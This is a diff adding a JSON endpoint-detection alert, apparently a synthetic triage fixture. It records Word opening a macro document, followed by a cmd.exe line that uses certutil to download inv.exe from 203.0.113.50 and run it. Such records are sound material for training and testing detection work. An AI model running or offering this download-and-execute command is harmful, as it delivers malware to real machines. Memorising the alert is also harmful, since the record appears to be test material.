@@ -1,0 +1,62 @@
+{
+ "alert_id": "HOLD2-09",
+ "title": "Word started a command shell",
+ "source": "EDR",
+ "host": "WS-ACC-31",
+ "description": "A document opened from email was followed by shell activity.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\eclark"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:05Z",
+   "pid": 3900,
+   "ppid": 2000,
+   "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+   "command_line": "WINWORD.EXE /n \"C:\\Users\\eclark\\Downloads\\remittance_1127.docm\"",
+   "user": "CORP\\eclark"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:31Z",
+   "pid": 3910,
+   "ppid": 3900,
+   "image": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "cmd.exe /c certutil -urlcache -split -f http://203.0.113.50/inv.exe C:\\Users\\eclark\\AppData\\Local\\Temp\\inv.exe & C:\\Users\\eclark\\AppData\\Local\\Temp\\inv.exe",
+   "user": "CORP\\eclark"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:33Z",
+   "pid": 3920,
+   "ppid": 3910,
+   "image": "C:\\Windows\\System32\\certutil.exe",
+   "command_line": "certutil -urlcache -split -f http://203.0.113.50/inv.exe C:\\Users\\eclark\\AppData\\Local\\Temp\\inv.exe",
+   "user": "CORP\\eclark"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:38Z",
+   "pid": 3930,
+   "ppid": 3910,
+   "image": "C:\\Users\\eclark\\AppData\\Local\\Temp\\inv.exe",
+   "command_line": "C:\\Users\\eclark\\AppData\\Local\\Temp\\inv.exe",
+   "user": "CORP\\eclark"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:00:34Z",
+   "pid": 3920,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "203.0.113.50",
+   "dst_port": 80,
+   "protocol": "tcp",
+   "bytes_out": 400,
+   "bytes_in": 245000,
+   "domain": null
+  }
+ ]
+}
